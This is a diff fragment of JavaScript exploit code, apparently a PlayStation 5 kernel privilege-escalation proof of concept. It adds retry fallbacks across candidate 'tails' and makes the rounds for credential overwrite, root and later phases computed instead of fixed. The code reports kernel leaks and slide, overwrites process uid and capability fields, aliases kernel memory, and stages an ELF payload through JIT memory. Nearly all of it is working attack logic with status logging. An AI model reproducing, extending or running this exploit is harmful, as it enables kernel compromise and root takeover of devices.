+    p1410Sync('P1410F', `ready=${q.exploitReady ? 1 : 0}|p24=${q.p24pg}|tail=${q.p24FromC2?'c2':'c1'}|slot=${hitSlot}|ncand=${q.candFds.length}|ntgt=${q.targets ? q.targets.length : 0}|hit=${hit}|ok=${hit >= 0 ? 1 : 0}|try=${tryNo}/${tryTotal}|fb=${q.fbCount || 0}|vals=${vals.join(',')}|err=${err}`);
+    if (hit < 0 && q.exploitReady) {
+      const nextIdx = (q.tailIdx || 0) + 1;
+      const nextTailWrite = R + 1;
+      const nextInjStart = nextTailWrite + 1;
+      const tcount = q.targets ? q.targets.length : 0;
+      const nextProbe = nextInjStart + tcount;
+      const nextCred = nextProbe + 1;
+      const maxTries = P1410_MAX_TAIL_TRIES || 3;
+      const canTail = nextIdx < q.tails.length && nextIdx < maxTries && (nextCred + P1410_FALLBACK_RESERVE < P1410_ROUNDS);
+      if (canTail) {
+        const prevDesc = q.tails[q.tailIdx].desc;
+        const prevKfake = q.fakeK.toString();
+        q.fbCount = (q.fbCount || 0) + 1;
+        p1410ApplyTail(q, nextIdx);
+        q.tailWriteR = nextTailWrite;
+        q.injStart = nextInjStart;
+        q.injN = tcount;
+        q.probeR = nextProbe;
+        q.credR = nextCred;
+        q.rootR = q.credR + 1;
+        q.phaseR = q.rootR + 1;
+        p1410Sync('P1410FB', `mode=nextTail|from=${tryNo}/${tryTotal}|prev=${prevDesc}|prevKfake=0x${prevKfake}|next=${nextIdx + 1}/${q.tails.length}|tail=${q.tails[nextIdx].desc}|p24=${q.p24pg}|c2=${q.p24FromC2 ? 1 : 0}|injStart=${q.injStart}|probeR=${q.probeR}|fb=${q.fbCount}|err=${err}`);
+        return false;
+      }
+    }
     return false;
   }
-  if (R === 66) {
+  if (R === q.credR) {
     const err = p1410ReadErrno(v, q);
     let lo = -1, hi = -1;
     try { const b = read_memory(q.out1, 4, 'P1410CLO'); lo = p1410U32(b, 0); } catch (e) {}
@@ -1542,7 +1635,7 @@ function poc_done() {
     p1410Sync('P1410L', `pid=${q.pid}|mask=${h64(mask)}|hash=${h64(phash)}|d1=${d1}|d2=${d2}|dmap=${h64(dm)}|bucket=${h64(bucket)}|preSf=${h64(preSf)}|preT=${h64(preT)}|preQa=${h64(preQa)}|preUt=${h64(preUt)}|newSf=${h64(newSf)}|newT=${h64(newT)}|newQa=${h64(newQa)}|newUt=${h64(newUt)}|staticOk=${staticOK ? 1 : 0}|phase=${q.phase}|err=${err}`);
     return false;
   }
-  if (R === 67) {
+  if (R === q.rootR) {
     if (q.phase !== 'root') { p1410Sync('P1410H', `skip=1|phase=${q.phase}`); return false; }
     const err = p1410ReadErrno(v, q);
     let uidV = -1, ruidV = -1, svuidV = -1, refV = -1, gidV = -1;
@@ -1568,7 +1661,7 @@ function poc_done() {
     p1410Sync('P1410H', `step=prep|cred=0x${q.cred.toString(16)}|uidV=${uidV}|ruidV=${ruidV}|svuidV=${svuidV}|refV=${refV}|gidV=${gidV}|crossVal=0x${(crossVal >>> 0).toString(16)}|capsLo=0x${(capsLo >>> 0).toString(16)}|capsHi=0x${(capsHi >>> 0).toString(16)}|preCred=0x${(preCred >>> 0).toString(16)}|cross67=0x${(cross67 >>> 0).toString(16)}|svuid48=${svuid48}|seteuid48=${seteuid48}|uidA=${uidA}|euidA=${euidA}|prepOk=${q.rootPrepOk ? 1 : 0}|phase=${q.phase}|err=${err}`);
     return false;
   }
-  if (R >= 68) {
+  if (R >= q.phaseR) {
     const ph = q.lastPhase;
     if (ph === 'root2') {
       const err = p1410ReadErrno(v, q);
@@ -2413,9 +2506,12 @@ function poc_done() {
     }
     if (ph === 'cleanup') {
       if (q.cleanupN > 0) q.cleanupCur = q.cleanupStartUsed + q.cleanupN;
+      if (q.cleanupInitQueued) q.cleanupInitDone = true;
       const err = p1410ReadErrno(v, q);
-      if (R === P1410_ROUNDS - 1) {
-        p1410Sync('P1410$', `leak=${q.leak}|slide=0x${q.slide.toString(16)}|ready=${q.exploitReady ? 1 : 0}|hit=${q.hitFd}|rootOk=${q.rootOk ? 1 : 0}|pid=${q.pid}|dmap=0x${q.dmapBase.toString(16)}|alias=0x${q.dmapAlias.toString(16)}|pageOk=${q.pageOk ? 1 : 0}|aliasOk=${q.aliasOk ? 1 : 0}|verifyOk=${q.verifyOk ? 1 : 0}|rootFinal=${q.dbgRootFinal ? 1 : 0}|cleanup=${q.cleanupCur}|rangeEnd=${q.cleanupEnd}|testOk=${q.testOk ? 1 : 0}|copyOk=${q.pageCopyOk ? 1 : 0}|gpuDirect=${q.gpuDirectOk ? 1 : 0}|jitBits=${q.jitBitsOk ? 1 : 0}|jxOk=${q.jxOk ? 1 : 0}|jxEax=0x${(q.jxEax >>> 0).toString(16)}|elfOk=${q.elfOk ? 1 : 0}|elfLoads=${q.elfLoads}|elfRela=${q.elfRela}|elfSym=${q.elfSym}|elfUnres=${q.elfUnresolved}|chunksOk=${q.jxChunksOk}|imageOk=${q.jxImageOk ? 1 : 0}|stubOk=${q.stubOk ? 1 : 0}|entryOut=${q.entryOut}|entryOk=${q.jxEntryOk ? 1 : 0}|kpM=${q.kpMaster}|kpV=${q.kpVictim}|kpP=${q.kpPipe0},${q.kpPipe1}|kpipe=0x${q.kpPipeFile.toString(16)}|kdata=0x${q.kpKdata.toString(16)}|phase=${q.phase}|err=${err}`);
+      const remaining = q.closeEnabled && q.cleanupCur <= q.cleanupEnd;
+      const finished = (q.cleanupInitDone && !remaining);
+      if (finished || R === P1410_ROUNDS - 1) {
+        p1410Sync('P1410$', `leak=${q.leak}|slide=0x${q.slide.toString(16)}|ready=${q.exploitReady ? 1 : 0}|hit=${q.hitFd}|rootOk=${q.rootOk ? 1 : 0}|pid=${q.pid}|dmap=0x${q.dmapBase.toString(16)}|alias=0x${q.dmapAlias.toString(16)}|pageOk=${q.pageOk ? 1 : 0}|aliasOk=${q.aliasOk ? 1 : 0}|verifyOk=${q.verifyOk ? 1 : 0}|rootFinal=${q.dbgRootFinal ? 1 : 0}|cleanup=${q.cleanupCur}|rangeEnd=${q.cleanupEnd}|testOk=${q.testOk ? 1 : 0}|copyOk=${q.pageCopyOk ? 1 : 0}|gpuDirect=${q.gpuDirectOk ? 1 : 0}|jitBits=${q.jitBitsOk ? 1 : 0}|jxOk=${q.jxOk ? 1 : 0}|jxEax=0x${(q.jxEax >>> 0).toString(16)}|elfOk=${q.elfOk ? 1 : 0}|elfLoads=${q.elfLoads}|elfRela=${q.elfRela}|elfSym=${q.elfSym}|elfUnres=${q.elfUnresolved}|chunksOk=${q.jxChunksOk}|imageOk=${q.jxImageOk ? 1 : 0}|stubOk=${q.stubOk ? 1 : 0}|entryOut=${q.entryOut}|entryOk=${q.jxEntryOk ? 1 : 0}|kpM=${q.kpMaster}|kpV=${q.kpVictim}|kpP=${q.kpPipe0},${q.kpPipe1}|kpipe=0x${q.kpPipeFile.toString(16)}|kdata=0x${q.kpKdata.toString(16)}|tries=${(q.tailIdx || 0) + 1}/${q.tails ? q.tails.length : 0}|fb=${q.fbCount || 0}|phase=${q.phase}|err=${err}`);
         const okAll = !!(q.exploitReady && q.verifyOk && q.dbgRootFinal && q.jxOk);
         globalThis.PS5_PROBE_SUCCESS = okAll;
         globalThis.PS5_PROBE_KIND = 'P1410';
